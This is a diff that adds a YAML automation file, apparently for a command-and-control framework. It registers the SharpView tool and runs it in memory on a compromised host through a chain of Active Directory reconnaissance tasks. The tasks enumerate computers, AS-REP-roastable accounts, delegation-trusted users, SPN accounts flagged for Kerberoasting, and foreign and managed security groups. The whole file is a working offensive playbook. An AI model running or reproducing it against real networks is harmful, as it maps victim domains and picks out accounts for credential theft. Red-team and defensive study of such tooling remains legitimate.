@@ -1,0 +1,195 @@
+name: "forge_net_SharpView"
+description: "Register and run SharpView via forge_net"
+trigger: manual
+run_as: self
+
+steps:
+  - name: "register forge_net_SharpView"
+    depends_on: []
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_register
+      payload_type: forge
+      params_dictionary:
+        collectionName: SharpCollection
+        commandName: SharpView
+        remove: false
+
+# get domain information
+  - name: "forge_net_SharpView Get-Domain"
+    depends_on:
+    - "register forge_net_SharpView"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-Domain"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get computer information
+  - name: "forge_net_SharpView Get-DomainComputer"
+    depends_on:
+    - "forge_net_SharpView Get-Domain"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainComputer -Properties dnshostname,operatingsystem,lastlogontimestamp,useraccountcontrol"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get kerberos asrep users
+  - name: "forge_net_SharpView Get-DomainUser -KerberosPreauthNotRequired"
+    depends_on:
+    - "forge_net_SharpView Get-Domain"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainUser -KerberosPreauthNotRequired -Properties samaccountname,useraccountcontrol,memberof"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get users trusted for kerberos constratined delegation
+  - name: "forge_net_SharpView Get-DomainUser -TrustedToAuth"
+    depends_on:
+    - "forge_net_SharpView Get-DomainUser -KerberosPreauthNotRequired"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainUser -TrustedToAuth -Properties samaccountname,useraccountcontrol,memberof"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get users trusted for kerberos unconstrained delegation
+  - name: "forge_net_SharpView unconstrained delegation"
+    depends_on:
+    - "forge_net_SharpView Get-DomainUser -TrustedToAuth"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: 'Get-DomainUser -LDAPFilter "(userAccountControl:1.2.840.113556.1.4.803:=524288)"'
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get users 
+  - name: "forge_net_SharpView Get-DomainUser"
+    depends_on:
+    - "forge_net_SharpView unconstrained delegation"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainUser -Properties samaccountname,description"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get users with an SPN for kerbroasting attacks 
+  - name: "forge_net_SharpView SPN"
+    depends_on:
+    - "forge_net_SharpView Get-DomainUser"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainUser -SPN -Properties samaccountname,memberof,serviceprincipalname"
+        version: 4.7_Any
+        execution: inline_assembly
+
+## users with group memberships in our domain and a foreign one
+  - name: "forge_net_SharpView Find-ForeignGroup"
+    depends_on:
+    - "forge_net_SharpView SPN"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Find-ForeignGroup"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# get domain groups 
+  - name: "forge_net_SharpView Get-DomainGroup"
+    depends_on:
+    - "forge_net_SharpView Find-ForeignGroup"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainGroup -Properties Name"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# find managed security groups 
+  - name: "forge_net_SharpView Find-ManagedSecurityGroups"
+    depends_on:
+    - "forge_net_SharpView Get-DomainGroup"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Find-ManagedSecurityGroups -Properties GroupName"
+        version: 4.7_Any
+        execution: inline_assembly
+
+# figure out who manages the managed security groups, look at ManagerName
+  - name: "forge_net_SharpView Get-DomainManagedSecurityGroup"
+    depends_on:
+    - "forge_net_SharpView Find-ManagedSecurityGroups"
+    inputs:
+      CALLBACK_ID: env.display_id
+    action: task_create
+    action_data:
+      callback_display_id: CALLBACK_ID
+      command_name: forge_net_SharpView
+      payload_type: forge
+      params_dictionary:
+        args: "Get-DomainManagedSecurityGroup"
+        version: 4.7_Any
+        execution: inline_assembly
